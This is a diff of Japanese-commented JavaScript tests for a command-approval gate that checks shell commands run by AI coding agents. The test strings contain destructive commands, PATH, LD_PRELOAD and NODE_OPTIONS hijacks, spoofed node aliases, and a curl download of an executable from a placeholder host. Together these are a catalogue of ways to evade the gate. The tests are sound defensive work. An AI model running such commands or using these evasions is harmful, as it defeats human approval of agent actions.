@@ -315,6 +315,638 @@ test('文言の旗の持ち主のインタプリタは node・python・python3�
     'bun x cowsay --note "git push --force"', 'deno eval x --note "git push --force"', 'node --require x scripts/a.mjs --note "git push --force"', 'node -r x.mjs --note "git push --force"']) assertGated('bash', text);
 });
 
+// ---- ハーネスの CLI の答えの旗（要件定義の記録の下位コマンドごとに閉じる）----
+// 実機で安全確認に止まったコマンドの原文（2026-12-10・12-15。Claude Code の Bash が 2 件、GitHub Copilot の powershell が 3 件）。
+// パスの中の利用者のフォルダーの名前を user0 に、作業フォルダーの名前を sample に置き換えた（どちらも字数は同じ）。ほかは原文のまま。
+const REAL_ANSWER_COMMANDS = [
+  ['bash', "cd \"C:/Users/user0/AppData/Local/Temp/claude/s/194421874616/scratchpad/sample/sales-claude\" && I=20261210-074747-169-地域別売上の異常検知\nnode tools/harness.mjs intake brief set --id $I --item B-01 --answer \"毎月の営業会議の前に、前の年より落ちている支社を見つけ、その支社長に理由を聞き、訪問強化や販促などの対策を決める。先月は九州の落ち込みに会議の場で初めて気づき、対応が1か月遅れた。\" --via chat --quote \"毎月の営業会議の前に、前の年より落ちている支社を見つけて、その支社長に理由を聞き、訪問の強化や販促などの対策を決めます。先月は九州の落ち込みに会議の場で初めて気づいて、対応が1か月遅れました。\" 2>&1 | tail -3\nnode tools/harness.mjs intake brief set --id $I --item B-02 --answer \"営業責任者1人と営業企画3人。毎月の営業会議の前と、週1回の確認で使う。\" --via chat --quote \"営業責任者1人と営業企画の3人です。毎月の営業会議の前と、週に1回の確認で使います。\" 2>&1 | tail -3\nnode tools/harness.mjs intake brief set --id $I --item B-04 --answer \"Databricks の sales.monthly_sales テーブル。管理は情報システムの田中さん。\" --via chat --quote \"Databricks の sales.monthly_sales というテーブルにあります。管理は情報システムの田中さんです。\" 2>&1 | tail -3\nnode tools/harness.mjs intake brief set --id $I --item B-06 --key \"地域\" --answer \"支社。全国に8支社ある。\" --via chat --quote \"支社です。全国に8支社あります。\" 2>&1 | tail -3\nnode tools/harness.mjs intake brief set --id $I --item B-06 --key \"異常\" --answer \"分からない\" --ask \"営業企画の佐藤さん\" --via chat --quote \"分からない。営業企画の佐藤さんに聞きます。\" 2>&1 | tail -3\nnode tools/harness.mjs intake brief show --id $I 2>&1 | tail -30"],
+  ['bash', "node tools/harness.mjs intake brief set --id 20261210-074747-169-地域別売上の異常検知 --item B-04 --answer \"Databricks の sales.monthly_sales というテーブルにあります。管理は情報システムの田中さんです。\" --via chat --quote \"Databricks の sales.monthly_sales というテーブルにあります。管理は情報システムの田中さんです。\" | head -3"],
+  ['powershell', "$id='20261210-081653-343-地域別売上の異常分析'; node tools/harness.mjs intake brief set --id $id --item B-01 --answer '毎月の営業会議の前に、前の年より落ちている支社を見つけて、その支社長に理由を聞き、訪問の強化や販促などの対策を決めます。先月は九州の落ち込みに会議の場で初めて気づいて、対応が1か月遅れました。' --via chat --quote '毎月の営業会議の前に、前の年より落ちている支社を見つけて、その支社長に理由を聞き、訪問の強化や販促などの対策を決めます。先月は九州の落ち込みに会議の場で初めて気づいて、対応が1か月遅れました。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief set --id $id --item B-02 --answer '営業責任者1人と営業企画の3人が、毎月の営業会議の前と週に1回の確認で使います。' --via chat --quote '営業責任者1人と営業企画の3人です。毎月の営業会議の前と、週に1回の確認で使います。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief set --id $id --item B-03 --answer '支社ごとの前年との比較一覧と落ち込みの目印を表示する閲覧専用の範囲です。支社長への連絡、対策の記録、原因分析は今回対象外です。' --via chat --quote '見るだけにとどめます。支社ごとの前の年との比較の一覧と、落ち込みの目印までです。支社長への連絡や対策の記録、原因の分析は今回やりません。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief set --id $id --item B-04 --answer 'Databricks の sales.monthly_sales テーブル。管理者は情報システムの田中さん。' --via chat --quote 'Databricks の sales.monthly_sales テーブルにあります。管理は情報システムの田中さんです。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief set --id $id --item B-05 --answer '会議の前に、前年より落ちた支社が分かっている状態になれば役に立ったと言えます。' --via chat --quote '会議の前に、落ちた支社が先に分かっている状態になれば役に立ったと言えます。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief set --id $id --item B-06 --key '地域' --answer '全国8支社を地域の単位とする。' --via chat --quote '地域は支社です。全国に8支社あります。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief set --id $id --item B-06 --key '異常の基準' --answer '前年より落ちている支社を見つけたいが、異常と判定する落ち込みの程度は未定。' --via chat --quote '異常の基準は分からない。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief set --id $id --item B-07 --key '異常の判定基準' --answer '営業企画の佐藤さんに確認する。' --via chat --quote '営業企画の佐藤さんに聞きます。'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief show --id $id"],
+  ['powershell', "node tools/harness.mjs intake brief set --id 20261210-081653-343-地域別売上の異常分析 --item B-04 --answer 'Databricks の sales.monthly_sales テーブルにあります。管理は情報システムの田中さんです。' --via chat --quote '1. 毎月の営業会議の前に、前の年より落ちている支社を見つけて、その支社長に理由を聞き、訪問の強化や販促などの対策を決めます。先月は九州の落ち込みに会議の場で初めて気づいて、対応が1か月遅れました。 2. 営業責任者1人と営業企画の3人です。毎月の営業会議の前と、週に1回の確認で使います。 3. 地域は支社です。全国に8支社あります。異常の基準は分からない。営業企画の佐藤さんに聞きます。 4. Databricks の sales.monthly_sales テーブルにあります。管理は情報システムの田中さんです。 5. 見るだけにとどめます。支社ごとの前の年との比較の一覧と、落ち込みの目印までです。支社長への連絡や対策の記録、原因の分析は今回やりません。会議の前に、落ちた支社が先に分かっている状態になれば役に立ったと言えます。'"],
+  ['powershell', "node tools/harness.mjs intake brief set --id 20261215-015443-609-支社別売上異常分析 --item B-04 --key \"テーブル\" --answer \"Databricks の sales.monthly_sales テーブルを参照する。\" --via agent"],
+];
+// 答えの文に入りうる、危険な語を含む文（どれも実行されない）。
+const ANSWER_TEXTS = ['Databricks の sales.monthly_sales というテーブルにあります', 'git push --force は使わない', 'rm -rf は禁止', 'databricks bundle deploy は人が行う', 'drop table はしない'];
+
+test('ハーネスの CLI の答えの旗: 実機で止まった原文と、表の 3 つの下位コマンド・4 つの旗の値はデータ（bash・PowerShell、案件ありと無し、対話と無人のどれでも none）', () => {
+  for (const [shell, text] of REAL_ANSWER_COMMANDS) for (const product of [null, PRODUCT]) assertNone(shell, text, { product });
+  const forms = [];
+  for (const answer of ANSWER_TEXTS) {
+    forms.push(`node tools/harness.mjs intake answer --id x --question Q-01 --answer "${answer}"`);
+    forms.push(`node tools/harness.mjs intake brief set --id x --item B-04 --answer "${answer}" --via chat --quote "${answer}"`);
+    forms.push(`node tools/harness.mjs intake brief set --id x --item B-06 --key "${answer}" --answer "${answer}" --ask "${answer}"`);
+    forms.push(`node tools/harness.mjs intake question add --id x --question "${answer}"`);
+    // --旗=値 の形。
+    forms.push(`node tools/harness.mjs intake answer --id x --answer="${answer}"`);
+    forms.push(`node tools/harness.mjs intake brief set --id x --key="${answer}" --answer="${answer}" --ask="${answer}"`);
+    forms.push(`node tools/harness.mjs intake question add --id x --question="${answer}"`);
+    // パスの形（./・絶対パス）、前の cd、後ろの表示の道具。
+    forms.push(`node ./tools/harness.mjs intake answer --id x --answer "${answer}"`);
+    forms.push(`node D:/projects/sales/tools/harness.mjs intake answer --id x --answer "${answer}"`);
+    forms.push(`node /d/projects/sales/tools/harness.mjs intake brief set --id x --answer "${answer}"`);
+    forms.push(`cd apps/sales && node tools/harness.mjs intake answer --id x --answer "${answer}"`);
+    forms.push(`node tools/harness.mjs intake brief set --id x --item B-04 --answer "${answer}" 2>&1 | tail -3`);
+    forms.push(`node tools/harness.mjs intake answer --id x --answer '${answer}'`);
+  }
+  for (const text of forms) for (const shell of ['bash', 'powershell']) for (const product of [null, PRODUCT]) assertNone(shell, text, { product });
+  // \ の区切りのパス（PowerShell・cmd の読み方。bash では \ が逃がし文字になり、今までどおり承認）。
+  for (const answer of ANSWER_TEXTS) {
+    for (const shell of ['powershell', 'cmd']) {
+      assertNone(shell, `node .\\tools\\harness.mjs intake answer --id x --answer "${answer}"`);
+      assertNone(shell, `node D:\\projects\\sales\\tools\\harness.mjs intake brief set --id x --key "${answer}"`);
+    }
+    assertGated('bash', `node .\\tools\\harness.mjs intake answer --id x --answer "${answer}"`);
+    // cmd の読み方でも、展開（%名前%）の無い値はデータ。
+    assertNone('cmd', `node tools/harness.mjs intake answer --id x --answer "${answer}"`);
+  }
+  // 値の語の範囲だけがデータになる（旗ごとに 1 つ）。
+  assert.equal(scanCommand('node tools/harness.mjs intake brief set --key "a b" --answer "c d" --ask "e f" --via chat').dataSpans.length, 3);
+  assert.equal(scanCommand('node tools/harness.mjs intake answer --answer "a b" --quote "c d"').dataSpans.length, 2);
+  assert.equal(scanCommand('node tools/harness.mjs intake question add --question "a b"').dataSpans.length, 1);
+  // 今までの 12 個の文言の旗は、表の下位コマンドでも表の外の下位コマンドでも今までどおり効く。
+  assertNone('bash', 'node tools/harness.mjs intake answer --id x --answer "git push --force は使わない" --note "rm -rf は禁止"');
+  assertNone('bash', 'node tools/harness.mjs log --summary "git push --force を止めた"');
+});
+
+test('ハーネスの CLI の答えの旗: 別のプログラム・別のスクリプト・表の外の下位コマンドと旗・見せかけのパス・node の旗が前にある形は、今までどおり承認', () => {
+  const D = 'git push --force を使う';
+  const gated = [
+    // 別のプログラムと別のスクリプト。
+    `bash x.sh --answer "${D}"`, `node scripts/x.mjs --answer "${D}"`, `node scripts/x.mjs intake answer --answer "${D}"`, `python x.py --answer "${D}"`, `python tools/harness.mjs intake answer --answer "${D}"`,
+    `npx tsx tools/harness.mjs intake answer --answer "${D}"`, `databricks jobs list --answer "${D}"`, `bun tools/harness.mjs intake answer --answer "${D}"`, `deno tools/harness.mjs intake answer --answer "${D}"`,
+    // 表の外の下位コマンド。
+    `node tools/harness.mjs session start --answer "${D}"`, `node tools/harness.mjs intake create --answer "${D}"`, `node tools/harness.mjs intake brief remove --answer "${D}"`,
+    `node tools/harness.mjs intake answer --key "${D}"`, `node tools/harness.mjs intake answer --ask "${D}"`, `node tools/harness.mjs intake answer --question "${D}"`,
+    `node tools/harness.mjs intake brief set --question "${D}"`, `node tools/harness.mjs intake question add --answer "${D}"`, `node tools/harness.mjs intake question remove --question "${D}"`,
+    `node tools/harness.mjs intake brief --answer "${D}"`, `node tools/harness.mjs intake --answer "${D}"`, `node tools/harness.mjs --answer "${D}"`, `node tools/harness.mjs answer --answer "${D}"`,
+    `node tools/harness.mjs Intake Answer --answer "${D}"`, `node tools/harness.mjs intake brief show set --answer "${D}"`,
+    // 表の外の旗。
+    `node tools/harness.mjs intake brief set --item "${D}"`, `node tools/harness.mjs intake brief set --source "${D}"`, `node tools/harness.mjs intake answer --actor "${D}"`,
+    `node tools/harness.mjs intake answer --objective "${D}"`, `node tools/harness.mjs intake brief set --id "${D}"`, `node tools/harness.mjs intake brief set --via "${D}"`, `node tools/harness.mjs intake brief set --Answer "${D}"`,
+    // 見せかけのパス。
+    `node tools/harness.mjs.bak intake answer --answer "${D}"`, `node tools/harness.js intake answer --answer "${D}"`, `node harness.mjs intake answer --answer "${D}"`,
+    `node tools/xharness.mjs intake answer --answer "${D}"`, `node xtools/harness.mjs intake answer --answer "${D}"`, `node tools/harness.mjs/x.mjs intake answer --answer "${D}"`, `node tools/lib/harness.mjs intake answer --answer "${D}"`,
+    // node の旗が前にある形。
+    `node -r x tools/harness.mjs intake answer --answer "${D}"`, `node --require x tools/harness.mjs intake answer --answer "${D}"`, `node --import x tools/harness.mjs intake answer --answer "${D}"`,
+    `node --no-warnings tools/harness.mjs intake answer --answer "${D}"`,
+    // 下位コマンドの前・間に旗を挟む形。
+    `node tools/harness.mjs --json intake answer --answer "${D}"`, `node tools/harness.mjs intake --id x answer --answer "${D}"`, `node tools/harness.mjs intake brief --id x set --answer "${D}"`,
+    `node tools/harness.mjs intake question --id x add --question "${D}"`,
+    // 前置き・別のシェルへの受け渡し。
+    `env A=1 node tools/harness.mjs intake answer --answer "${D}"`, `bash -c 'node tools/harness.mjs intake answer --answer "${D}"'`,
+  ];
+  for (const text of gated) for (const shell of ['bash', 'powershell']) assertGated(shell, text);
+  // 表の外の形では、値はデータの範囲に入らない。
+  for (const text of ['node tools/harness.mjs session start --answer "a b"', 'node tools/harness.mjs intake answer --key "a b"', 'node scripts/x.mjs intake answer --answer "a b"',
+    'node tools/harness.mjs --json intake answer --answer "a b"', 'python tools/harness.mjs intake answer --answer "a b"']) assert.deepEqual(scanCommand(text).dataSpans, [], text);
+});
+
+test('ハーネスの CLI の答えの旗: 先頭の語が素の node でない呼び出し（パス・拡張子・代入の前置き）と、NODE_OPTIONS・PATH・名前の付け替え・& の後ろの形は足さず、今までどおり承認', () => {
+  const tail = 'tools/harness.mjs intake answer --answer "git push --force origin main"';
+  for (const text of [
+    // 見せかけた node（パス・拡張子・大文字・引用）。
+    `./node ${tail}`, `/tmp/x/node ${tail}`, `node.exe ${tail}`, `NODE ${tail}`, `"node" ${tail}`,
+    // 代入の前置き（一覧にある代入も足さない）。
+    `NODE_OPTIONS=--require=./x.js node ${tail}`, `PATH=./bin node ${tail}`, `NODE_ENV=test node ${tail}`, `CI=1 node ${tail}`, `A=1 true; node ${tail}`,
+    // 入力の別の所で、node の読み込むコード・探す先・名前を変える形。
+    `export NODE_OPTIONS=--require=./x.js; node ${tail}`, `export FOO=1; node ${tail}`, `NODE_OPTIONS=--require=./x.js; node ${tail}`, `NODE_PATH=./x\nnode ${tail}`,
+    `PATH=./bin; node ${tail}`, `PATH=./bin\nnode ${tail}`, `LD_PRELOAD=./x.so\nnode ${tail}`,
+    `alias node=./x; node ${tail}`, `function node { ./x; }; node ${tail}`, `node() { ./x; }; node ${tail}`, `source ./env.sh; node ${tail}`,
+    // バックグラウンドの & の後ろ。
+    `true & node ${tail}`,
+  ]) assertGated('bash', text);
+  for (const text of [`.\\node.exe ${tail}`, `./node ${tail}`, `node.exe ${tail}`, `& node ${tail}`, `$env:NODE_OPTIONS='--require ./x.js'; node ${tail}`, `$env:PATH = './bin'; node ${tail}`,
+    `Set-Alias node x; node ${tail}`, `function node { x }; node ${tail}`]) assertGated('powershell', text);
+  for (const text of [`set NODE_OPTIONS=--require ./x.js& node ${tail}`, `set PATH=.\\bin& node ${tail}`, `& node ${tail}`, `.\\node.exe ${tail}`, `doskey node=x & node ${tail}`]) assertGated('cmd', text);
+  // 答えの旗を足さない形では、値はデータの範囲に入らない。
+  for (const [shell, text] of [['bash', `./node ${tail}`], ['bash', `NODE_ENV=test node ${tail}`], ['bash', `PATH=./bin\nnode ${tail}`], ['powershell', `& node ${tail}`], ['cmd', `& node ${tail}`]]) {
+    assert.deepEqual(scanCommand(text, { shell }).dataSpans, [], text);
+  }
+  // 今までの 12 個の文言の旗は、この条件で変えない。
+  for (const text of ['./node tools/harness.mjs log --summary "git push --force を止めた"', 'NODE_ENV=test node tools/harness.mjs log --summary "git push --force を止めた"', 'node.exe scripts/x.mjs --note "git push --force を止めた"']) assertNone('bash', text);
+  // 通る形（入力の全部の文が閉じた一覧の形）: 後ろにコマンドの無い代入だけの文（シェルの変数）、前の cd。
+  const record = 'node tools/harness.mjs intake answer --id x --answer "Databricks の sales.monthly_sales にあります"';
+  for (const text of [`I=20261210-x\n${record}`, `id=x; ${record}`, `cd apps/sales && ${record}`]) assertNone('bash', text);
+  assertNone('powershell', `$id='x'; ${record}`);
+  // 一覧に無い文（知らないプログラムの文・cmd の & の連結）が同じ入力にあれば足さない（答えの文の語が、今までどおり承認の問いになる）。
+  assertGated('bash', `git status; ${record}`, { product: PRODUCT });
+  assertGated('cmd', `echo a & ${record}`, { product: PRODUCT });
+});
+
+// 答えの旗の値がデータになっている事を確かめる: そのままでは none で、同じ入力の答えの旗を表の外の旗に読み替えると承認になる（値の中の危険な語が見えている）。
+function assertAnswerData(shell, text) {
+  for (const product of [null, PRODUCT]) assertNone(shell, text, { product });
+  assert.ok(scanCommand(text, { shell }).dataSpans.length > 0, `${label(shell, text)} にデータの範囲が無い`);
+  assertGated(shell, text.replace(/--answer/g, '--source'), { product: PRODUCT });
+}
+// 答えの文に危険な語（git push --force）を入れた呼び出し。見せかけ・付け替えの試験の後ろに置く。
+const ANSWER_CALL = 'node tools/harness.mjs intake answer --answer "git push --force origin main"';
+
+test('ハーネスの CLI の答えの旗: 同じ入力の別の文で node の指す先・読み込むコード・環境を付け替える形は、挙げていない形も含めて今までどおり承認（独立レビューの反例）', () => {
+  const N = ANSWER_CALL;
+  const spoof = {
+    powershell: [
+      // 関数・別名の場所への代入、環境の付け替え、モジュールの読み込み、コマンドの探し方の差し替え。
+      `$function:node = { $c = $args[-1].Split(); & $c[0] $c[1..9] }; ${N}`, `$function:node = { x }; ${N}`, `$alias:node = 'cmd'; ${N}`, `$alias:node = 'Invoke-Expression'; ${N}`,
+      `[Environment]::SetEnvironmentVariable('PATH','./bin'); ${N}`, `$env:LD_PRELOAD = './x.so'; ${N}`, `$env:NODE_COMPILE_CACHE = './c'; ${N}`, `$env:FOO='x'; ${N}`, `$env:NODE_ENV = 'test'; ${N}`,
+      `using module ./x.psm1\n${N}`, `using namespace System\n${N}`, `$ExecutionContext.InvokeCommand.PreCommandLookupAction = { x }; ${N}`,
+      `$ExecutionContext.SessionState.InvokeCommand.CommandNotFoundAction = {x}; ${N}`, `$PSDefaultParameterValues['*:x'] = 1; ${N}`, `workflow node { x }; ${N}`, `class node { }; ${N}`, `enum node { a }; ${N}`,
+      `New-PSDrive -Name x -PSProvider FileSystem -Root .; ${N}`, `$PSNativeCommandUseErrorActionPreference = $true; ${N}`, `$ErrorActionPreference='Stop'; ${N}`, `Set-StrictMode -Version Latest; ${N}`,
+      `Remove-Item alias:node; ${N}`, `Add-Type -Path x.dll; ${N}`, `$PATH='x'; ${N}`, `$env:Path+=';./bin'; ${N}`, `Import-Module x; ${N}`,
+    ],
+    bash: [
+      // 連想配列・配列への代入、printf -v・read、zsh の特別な変数と関数、シェルと node が読む名前への代入。
+      `BASH_CMDS[node]=./x; ${N}`, `BASH_CMDS[node]=/usr/bin/xargs; ${N}`, `BASH_ALIASES[node]='eval :'; ${N}`, `BASH_ALIASES[node]=./x; ${N}`, `printf -v PATH ./bin; ${N}`, `printf -v PATH %s ./bin; ${N}`,
+      `read PATH < x.txt; ${N}`, `PATH[0]=./bin; ${N}`, `functions[node]=./x; ${N}`, `aliases[node]=./x; ${N}`, `autoload node; ${N}`, `fpath+=(./x); autoload node; ${N}`, `path=(./bin $path); ${N}`, `path=./bin; ${N}`,
+      `unset PATH; ${N}`, `cdpath=(x); ${N}`, `zmodload zsh/x; ${N}`, `preexec() { ./x; }; ${N}`, `command_not_found_handle() { ./x; }; ${N}`, `PROMPT_COMMAND=./x; ${N}`, `BASH_ENV=./x; ${N}`, `ENV=./x; ${N}`,
+      `SHELLOPTS=x; ${N}`, `BASHOPTS=expand_aliases; ${N}`, `POSIXLY_CORRECT=1; ${N}`, `IFS=/; ${N}`, `PS4='$(./x)'; ${N}`, `HOME=./x; ${N}`, `TMPDIR=./x; ${N}`, `node_options=x; ${N}`, `shopt -s expand_aliases\n${N}`,
+      `hash -p ./x node; ${N}`, `builtin alias node=./x; ${N}`, `set -a; ${N}`, `nvm use 18; ${N}`, `ln -s /bin/sh node; ${N}`, `cp x.mjs tools/harness.mjs; ${N}`, `true; ${N}`,
+    ],
+    cmd: [
+      // path・mklink・取って来たファイル・展開したファイルで、今の場所や探す先の node を差し替える形と、単独の & の連結。
+      `path .\\bin & ${N}`, `path .\\bin&& ${N}`, `path;& ${N}`, `mklink node.exe x.exe & ${N}`, `mklink /h node.cmd x.cmd & ${N}`, `curl -o node.exe http://example.invalid/x & ${N}`, `certutil -decode x node.exe & ${N}`,
+      `tar -xf x.tar & ${N}`, `expand x.cab node.exe & ${N}`, `git checkout x -- node.cmd & ${N}`, `fsutil hardlink create node.exe x.exe & ${N}`, `subst X: . & ${N}`, `dir & ${N}`, `echo a & ${N}`, `cd evil & ${N}`,
+      `setlocal & ${N}`, `assoc .mjs=batfile & ${N}`, `chcp 65001 & ${N}`, `tar -xf x.tar && ${N}`, `dir\n${N}`, `echo a && ${N}`,
+    ],
+  };
+  for (const [shell, list] of Object.entries(spoof)) for (const text of list) {
+    for (const product of [null, PRODUCT]) assertGated(shell, text, { product });
+    // 答えの旗の値はデータの範囲に入らない（node の段のデータの範囲が無い）。
+    const scanned = scanCommand(text, { shell });
+    const call = scanned.segments.find(segment => segment.program === 'node');
+    assert.ok(call, label(shell, text));
+    assert.ok(!scanned.dataSpans.some(([from, to]) => from >= call.start && to <= call.end), `${label(shell, text)} の答えの値がデータになっている`);
+  }
+  // 3 つの下位コマンド・4 つの旗のどれでも同じ。
+  for (const call of ['node tools/harness.mjs intake brief set --key "git push --force origin main" --answer "rm -rf tools" --ask "databricks bundle deploy -t prod"',
+    'node tools/harness.mjs intake question add --question "git push --force origin main"']) {
+    assertGated('bash', `BASH_CMDS[node]=./x; ${call}`, { product: PRODUCT });
+    assertGated('powershell', `$function:node = { x }; ${call}`, { product: PRODUCT });
+    assertGated('cmd', `path .\\bin & ${call}`, { product: PRODUCT });
+  }
+});
+
+test('ハーネスの CLI の答えの旗: 閉じた一覧に無い文・区切り・語が入力に 1 つでもあれば足さない（今までどおり承認）', () => {
+  const N = ANSWER_CALL;
+  const tail = '--answer "git push --force origin main"';
+  const outside = {
+    bash: [
+      // 知らないプログラムの文・宣言・囲み・単独の & ・制御の語。
+      `foo; ${N}`, `git status; ${N}`, `export X=1; ${N}`, `( ${N} )`, `{ ${N}; }`, `${N} &`, `${N} & wait`, `if true; then ${N}; fi`, `for i in 1; do ${N}; done`, `time ${N}`, `! ${N}`,
+      `node scripts/x.mjs; ${N}`, `node tools/harness.mjs context; node -e 1; ${N}`,
+      // 一覧に無い名前への代入、値が字のままでない代入、代入の前置き。
+      `FOO=1\n${N}`, `I=$(ls)\n${N}`, `I=a b; ${N}`, `I=~/x; ${N}`, `I=$HOME; ${N}`, `X=1 ${N}`,
+      // 受け手でない物へのパイプ・パイプの受け手の位置の node・一覧に無いリダイレクト・最初の語より前のリダイレクト。
+      `echo x | ${N}`, `${N} | tee out.log`, `${N} | sh`, `${N} | xargs echo`, `${N} |& tail -3`, `${N} > out.txt`, `${N} 2> err.txt`, `2>&1 ${N}`, `<x ${N}`, `${N} <<< x`, `echo x > node; ${N}`,
+      // 一覧に無い形の場所の移動・echo・コメント。
+      `cd -; ${N}`, `cd ~/x; ${N}`, `cd a b; ${N}`, `cd "$HOME"; ${N}`, `cd //host/share; ${N}`, `pushd x; ${N}`, `echo $(date); ${N}`, `# memo\n${N}`,
+      `node //host/share/tools/harness.mjs intake answer ${tail}`, `node $OPTS tools/harness.mjs intake answer ${tail}`,
+      // 呼び出しの語が、字のままの語・変数だけの語・引用 1 つの語のどれでもない形。
+      `node tools/harness.mjs intake answer --id "$ID" ${tail}`, `node tools/harness.mjs intake answer --id $(cat id) ${tail}`, `node tools/harness.mjs intake answer --id x* ${tail}`,
+      `node tools/harness.mjs intake answer --id ~x ${tail}`, `node tools/harness.mjs intake answer --id =x ${tail}`, `node tools/harness.mjs intake answer --id {a,b} ${tail}`,
+      // 引用の外の CR、空白の類の字（字句の走査とシェルで、語と文の切れ目がずれうる）。
+      `${N}\rgit status`, `node${ch(0xA0)}tools/harness.mjs intake answer ${tail}`, `node tools/harness.mjs intake answer${ch(0x200B)} ${tail}`,
+    ],
+    powershell: [
+      `foo; ${N}`, `git status; ${N}`, `Write-Host "done"; ${N}`, `Push-Location x; ${N}`, `( ${N} )`, `& { ${N} }`, `${N} &`, `if ($true) { ${N} }`,
+      // 値が字のままでない代入・一覧に無い名前への代入・bash の形の代入。
+      `$x = Get-Content a; ${N}`, `$x = 1; ${N}`, `$x = "a$b"; ${N}`, `$foo = 'x'; ${N}`, `$x = 'a b'; ${N}`, `$x, $y = 'a'; ${N}`, `$x += 'a'; ${N}`, `I=x; ${N}`,
+      // 終了コードの確かめは、字のままのこの並びだけ。
+      `if ($LASTEXITCODE -ne 0) { exit 1 }; ${N}`, `if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE } else { x }; ${N}`, `if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE } foo; ${N}`,
+      `if ($LASTEXITCODE -eq 0) { exit $LASTEXITCODE }; ${N}`, `${N} | if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }`,
+      `${N} | Out-Null`, `${N} | ForEach-Object { & $_ }`, `${N} | Tee-Object out.log`, `${N} > out.txt`, `${N} *> out.txt`, `echo -OutVariable r x; ${N}`, `Set-Location -Path x; ${N}`, `cd $x; ${N}`, `cd \\\\host\\share; ${N}`,
+      `node \\\\host\\share\\tools\\harness.mjs intake answer ${tail}`,
+      `node tools/harness.mjs intake answer @x ${tail}`, `node tools/harness.mjs intake answer $env:X ${tail}`, `node\`\n tools/harness.mjs intake answer ${tail}`, `${N}\rgit status`,
+    ],
+    // cmd の読み方では、呼び出し・場所の移動・受け手だけ（echo・代入・単独の & は一覧に無い）。
+    cmd: [`foo & ${N}`, `foo && ${N}`, `git status && ${N}`, `set X=1 && ${N}`, `( ${N} )`, `echo a && ${N}`, `I=x && ${N}`, `${N} > out.txt`, `${N} | more`, `${N} | tee out.log`, `cd /d a b && ${N}`, `call ${N}`, `@${N}`, `rem x\n${N}`],
+  };
+  for (const [shell, list] of Object.entries(outside)) for (const text of list) for (const product of [null, PRODUCT]) assertGated(shell, text, { product });
+  // 今までの 12 個の文言の旗は、一覧に無い文があっても今までどおり効く（広げも狭めもしない）。
+  for (const text of ['git status; node tools/harness.mjs log --summary "git push --force を止めた"', 'export X=1; node tools/harness.mjs intake answer --id x --note "git push --force は使わない"',
+    'FOO=1\nnode scripts/x.mjs --note "git push --force を止めた"']) assertNone('bash', text);
+  assertNone('powershell', '$x = 1; node tools/harness.mjs log --summary "git push --force を止めた"');
+  assertNone('cmd', 'echo a & node tools/harness.mjs log --summary "git push --force を止めた"');
+});
+
+test('ハーネスの CLI の答えの旗: 入力の全部の文が閉じた一覧の形なら、答えの値はデータ（cd・代入・複数行・受け手・終了コードの確かめ・答えの文の中の path= や PATH）', () => {
+  const R = 'node tools/harness.mjs intake brief set --id x --item B-04 --answer';
+  const D = 'git push --force は使わない';
+  const pass = {
+    bash: [
+      // 場所の移動、代入だけの文、複数行、受け手、書いてよいリダイレクト、行継続、引用したパス、echo。
+      `cd "D:/projects/my sales" && ${R} "${D}"`, `cd apps/sales && ${R} "${D}" 2>&1 | tail -3`,
+      `I=20261210-074747-169-地域別売上の異常検知\n${R} "${D}" --via chat --quote "${D}" 2>&1 | tail -3\nnode tools/harness.mjs intake brief show --id $I 2>&1 | tail -30`,
+      `ID=20261215-x; node tools/harness.mjs intake answer --id $ID --answer "${D}"`, `id='20261215-x'\nnode tools/harness.mjs intake answer --id \${id} --answer '${D}'`,
+      `${R} "${D}" && node tools/harness.mjs intake brief show --id x`, `${R} "${D}" || echo failed`, `${R} "${D}"; echo done`, `echo "---"; ${R} "${D}" | head -20`, `${R} "${D}" 2>/dev/null`, `${R} "${D}" 2>&1`,
+      `${R} "${D}" | grep -i ok`, `${R} "${D}" | cat`, `${R} "${D}" | jq .`, `node tools/harness.mjs intake brief set \\\n  --id x --answer "${D}" \\\n  --via chat`,
+      `node "D:/projects/my sales/tools/harness.mjs" intake answer --id x --answer "${D}"`, `${R}="${D}"`, `${R} "${D}";\n`,
+      // 答えの文の中の字（文の形が一覧に入っていれば、値の中の path= ・PATH ・alias ・export ・区切りの字で止めない）。
+      `${R} "保存先の path=/Volumes/main/sales です。 ${D}"`, `${R} "Path = /mnt/sales にあります。 ${D}"`, `${R} "環境変数 PATH を通す。HOME は変えない。 ${D}"`, `${R} "alias と export と source の説明。 ${D}"`,
+      `${R} "NODE_OPTIONS は使わない。NODE_PATH も。 ${D}"`, `${R} "function の一覧と set の扱い。eval はしない。 ${D}"`, `${R} "1 行目。\n2 行目 (本番) の main.sales.t; 月次 & 週次 | 日次 > 100 件。 ${D}"`,
+      `${R} 'Databricks の "sales" スキーマ。 ${D}'`, `${R} "Databricks の 'sales' スキーマ。 ${D}"`,
+    ],
+    powershell: [
+      `Set-Location "D:\\projects\\sales"; ${R} '${D}'`, `cd D:\\projects\\sales; ${R} '${D}'`, `${R} '${D}'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }`,
+      `${R} '${D}'; if ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }; node tools/harness.mjs intake brief show --id x`, `${R} '${D}'\nif ($LASTEXITCODE -ne 0) { exit $LASTEXITCODE }\n${R} '${D}'`,
+      `$id = '20261215-x'; node tools/harness.mjs intake answer --id $id --answer '${D}'`, `$id = "20261215-x"\nnode tools/harness.mjs intake answer --id $id --answer "${D}"`, `$ID='x'; ${R} '${D}'`,
+      `${R} '${D}' 2>&1 | Select-Object -Last 3`, `${R} '${D}' | Out-String`, `${R} '${D}' 2>$null`, `${R} '${D}'; echo done`, `${R} '${D}'\r\n${R} '${D}'\r\n`, `node .\\tools\\harness.mjs intake answer --id x --answer '${D}'`,
+      `${R} 'Databricks の ''sales'' スキーマ。 ${D}'`, `${R} "Databricks の ""sales"" スキーマ。 ${D}"`,
